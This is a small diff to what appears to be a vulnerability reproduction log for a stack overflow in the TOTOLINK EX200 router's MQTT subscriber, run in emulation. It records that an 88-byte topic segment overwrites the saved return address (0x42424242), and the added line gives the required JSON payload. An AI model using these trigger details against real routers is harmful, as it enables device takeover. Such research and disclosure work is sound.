@@ -2,6 +2,7 @@ TOTOLINK EX200 V5.2.3c.7200 - cste_sub MQTT topic overflow
 Emulated cs_broker + cste_sub, loopback client, private netns.
 
 anonymous CONNECT  -> CONNACK rc=0
+note: the message must carry a JSON payload (e.g. {"topicurl":"setting/setCSTEInfo"}); the overflow is in the topic last segment
 SUBSCRIBE          -> SUBACK granted=[0]
 control  last segment 32 bytes  -> saved RA 0x00405da0, process alive (2/2)
 trigger  last segment 88 bytes  -> saved RA 0x42424242, SIGSEGV pc=0x42424242, rc=139 (2/2)
